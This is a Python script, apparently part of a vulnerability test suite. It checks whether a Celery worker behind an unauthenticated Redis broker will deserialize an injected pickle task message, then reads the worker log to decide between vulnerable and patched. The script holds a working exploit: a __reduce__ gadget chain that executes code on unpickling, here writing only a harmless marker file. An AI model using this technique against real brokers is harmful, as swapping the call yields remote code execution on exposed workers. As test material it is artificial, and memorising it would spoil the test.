@@ -1,0 +1,252 @@
+#!/usr/bin/env python3
+"""vulnsuite verify probe for pickle task messages on an open Celery broker.
+
+inject <control format>: acts as a client that can only reach the message
+  broker. Over a raw Redis connection (no AUTH, no Celery or kombu code) it
+  waits for a worker to be consuming the celery queue, then pushes two task
+  messages for vsapp.add:
+  - a control in the format this Celery release's own client sends by
+    default (pickle-v1: task protocol 1 with a pickle body; json-v2: task
+    protocol 2 with a JSON body), asking for add(1300, 37);
+  - a task protocol 1 message with a pickle body that, besides add(2, 3),
+    holds a reduce call: unpickling it writes vs<7*191>-<task id>-<pid> to a
+    marker file through pathlib, with no shell and no process started.
+  It then waits for the worker to take both off the queue.
+--expect-vulnerable / --expect-patched: run on the worker side. They read the
+  worker's log for the outcome of the two messages, read the marker and
+  remove it.
+Prints one PASS/FAIL line; exit 0 only on PASS.
+"""
+import base64
+import json
+import operator
+import os
+import pathlib
+import pickle
+import re
+import socket
+import sys
+import time
+import uuid
+
+BROKER = (os.environ.get("VS_BROKER_HOST", "celery-redis"), 6379)
+QUEUE = "celery"
+TASK = "vsapp.add"
+MARKER = "/tmp/vs-celery-pickle-marker"
+IDS = "/tmp/vs-celery-pickle.ids"
+WORKER_LOG = "/var/log/celery/worker.out"
+PICKLE = "application/x-python-serialize"
+
+
+def fail(msg):
+    print("FAIL: " + msg)
+    sys.exit(1)
+
+
+class Redis(object):
+    def __init__(self, addr):
+        self.sock = socket.create_connection(addr, timeout=15)
+        self.buf = self.sock.makefile("rb")
+
+    def call(self, *args):
+        out = b"*%d\r\n" % len(args)
+        for a in args:
+            a = a if isinstance(a, bytes) else str(a).encode()
+            out += b"$%d\r\n%s\r\n" % (len(a), a)
+        self.sock.sendall(out)
+        return self.read()
+
+    def read(self):
+        line = self.buf.readline()
+        kind, rest = line[:1], line[1:].rstrip(b"\r\n")
+        if kind == b"+":
+            return rest.decode()
+        if kind == b"-":
+            raise RuntimeError(rest.decode())
+        if kind == b":":
+            return int(rest)
+        if kind == b"$":
+            n = int(rest)
+            if n < 0:
+                return None
+            data = self.buf.read(n + 2)[:-2]
+            return data.decode("utf-8", "replace")
+        if kind == b"*":
+            return [self.read() for _ in range(int(rest))]
+        raise RuntimeError("unexpected reply %r" % line)
+
+
+class Call(object):
+    """Pickles as a call of func(*args), made by whoever unpickles it."""
+
+    def __init__(self, func, *args):
+        self.func, self.args = func, args
+
+    def __reduce__(self):
+        return self.func, self.args
+
+
+def envelope(body, content_type, encoding, headers):
+    return json.dumps({
+        "body": base64.b64encode(body).decode(),
+        "content-encoding": encoding,
+        "content-type": content_type,
+        "headers": headers,
+        "properties": {
+            "correlation_id": str(uuid.uuid4()), "reply_to": str(uuid.uuid4()),
+            "delivery_mode": 2,
+            "delivery_info": {"exchange": QUEUE, "routing_key": QUEUE, "priority": 0},
+            "body_encoding": "base64",
+            "delivery_tag": str(uuid.uuid4()),
+        },
+    })
+
+
+def protocol1(task_id, args, extra=None):
+    body = {
+        "task": TASK, "id": task_id, "args": args, "kwargs": {}, "retries": 0,
+        "eta": None, "expires": None, "utc": True, "callbacks": None,
+        "errbacks": None, "timelimit": (None, None), "taskset": None,
+        "chord": None,
+    }
+    body.update(extra or {})
+    return envelope(pickle.dumps(body, protocol=4), PICKLE, "binary",
+                    {"vs-probe": task_id})
+
+
+def protocol2(task_id, args):
+    body = json.dumps([args, {}, {"callbacks": None, "errbacks": None,
+                                  "chain": None, "chord": None}])
+    return envelope(body.encode(), "application/json", "utf-8", {
+        "lang": "py", "task": TASK, "id": task_id, "root_id": task_id,
+        "parent_id": None, "group": None, "retries": 0, "eta": None,
+        "expires": None, "timelimit": [None, None],
+        "argsrepr": repr(tuple(args)), "kwargsrepr": "{}",
+        "origin": "vs-probe@broker-client",
+    })
+
+
+def inject(control_format):
+    build = {"pickle-v1": protocol1, "json-v2": protocol2}.get(control_format)
+    if build is None:
+        fail("usage: vs-celery-probe inject pickle-v1|json-v2")
+    for name in (MARKER, IDS):
+        try:
+            os.remove(name)
+        except OSError:
+            pass
+    try:
+        r = Redis(BROKER)
+        pong = r.call("PING")
+    except (OSError, RuntimeError) as e:
+        fail("broker %s:%d not usable without credentials: %s" % (BROKER[0], BROKER[1], e))
+    if pong != "PONG":
+        fail("PING -> %r" % (pong,))
+
+    start = time.time()
+    while time.time() - start < 120:
+        if "cmd=brpop" in r.call("CLIENT", "LIST") and r.call("SCARD", "_kombu.binding." + QUEUE):
+            break
+        time.sleep(2)
+    else:
+        fail("no worker is consuming queue %r on the broker" % QUEUE)
+
+    control, injected = str(uuid.uuid4()), str(uuid.uuid4())
+    text = Call(operator.mod, "vs%d-%s-%d",
+                (Call(operator.mul, 7, 191), injected, Call(os.getpid)))
+    write = Call(pathlib.Path.write_text, Call(pathlib.PosixPath, MARKER), text)
+    r.call("LPUSH", QUEUE, build(control, [1300, 37]))
+    r.call("LPUSH", QUEUE, protocol1(injected, [2, 3], {"vs": write}))
+
+    start = time.time()
+    while time.time() - start < 60:
+        if r.call("LLEN", QUEUE) == 0:
+            break
+        time.sleep(1)
+    else:
+        fail("worker did not take the messages off queue %r" % QUEUE)
+
+    with open(IDS, "w") as fh:
+        fh.write(control + " " + injected + "\n")
+    print("PASS inject: broker accepted unauthenticated LPUSH on queue %s; "
+          "worker took both messages; control=%s (%s) injected=%s (pickle-v1)"
+          % (QUEUE, control, control_format, injected))
+
+
+def outcome(log, task_id):
+    m = re.search(r"Task %s\[%s\] (succeeded in [0-9.e-]+s: \S+|raised [^\n]*)"
+                  % (re.escape(TASK), re.escape(task_id)), log)
+    if m:
+        return m.group(1)
+    m = re.search(r"Can't decode message body: (\w+)\((.*?)\) \[type:'([^']*)'[^\n]*%s"
+                  % re.escape(task_id), log)
+    if m:
+        return "refused: %s %s type=%s" % (m.group(1), m.group(2), m.group(3))
+    return None
+
+
+def worker_pid(pid):
+    try:
+        with open("/proc/%s/cmdline" % pid, "rb") as fh:
+            argv = fh.read().split(b"\0")
+    except OSError:
+        return False
+    return any(a.endswith(b"/celery") for a in argv) and b"worker" in argv
+
+
+def check(mode):
+    try:
+        with open(IDS) as fh:
+            control, injected = fh.read().split()
+    except (OSError, ValueError):
+        fail("no task ids recorded; the inject step did not complete")
+
+    start = time.time()
+    c_out = i_out = None
+    while time.time() - start < 60:
+        with open(WORKER_LOG, errors="replace") as fh:
+            log = fh.read()
+        c_out, i_out = outcome(log, control), outcome(log, injected)
+        if c_out and i_out:
+            break
+        time.sleep(1)
+    else:
+        fail("worker log has no outcome yet: control=%r injected=%r" % (c_out, i_out))
+
+    marker = None
+    if os.path.exists(MARKER):
+        with open(MARKER, errors="replace") as fh:
+            marker = fh.read().strip()
+        os.remove(MARKER)
+    os.remove(IDS)
+
+    if not re.match(r"succeeded in \S+: 1337$", c_out):
+        fail("control task %s: %s" % (control, c_out))
+    if mode == "--expect-vulnerable":
+        m = re.match(r"vs1337-%s-(\d+)$" % re.escape(injected), marker or "")
+        if m and worker_pid(m.group(1)) and re.match(r"succeeded in \S+: 5$", i_out):
+            print("PASS vulnerable: control add(1300, 37) returned 1337; the worker "
+                  "unpickled the injected message: marker=vs1337-<task id>-<worker pid>, "
+                  "written by the celery worker process, removed; its add(2, 3) returned 5")
+            return
+        fail("injected message: %s; marker=%r" % (i_out, marker))
+    if (i_out.startswith("refused: ContentDisallowed ") and "pickle" in i_out
+            and i_out.endswith("type=" + PICKLE) and marker is None):
+        print("PASS patched: control add(1300, 37) returned 1337; the worker refused "
+              "the injected message with ContentDisallowed (%s); marker=absent" % PICKLE)
+        return
+    fail("injected message: %s; marker=%r" % (i_out, marker))
+
+
+def main():
+    mode = sys.argv[1] if len(sys.argv) > 1 else ""
+    if mode == "inject":
+        inject(sys.argv[2] if len(sys.argv) > 2 else "")
+    elif mode in ("--expect-vulnerable", "--expect-patched"):
+        check(mode)
+    else:
+        fail("usage: vs-celery-probe inject pickle-v1|json-v2 | --expect-vulnerable | --expect-patched")
+
+
+if __name__ == "__main__":
+    main()
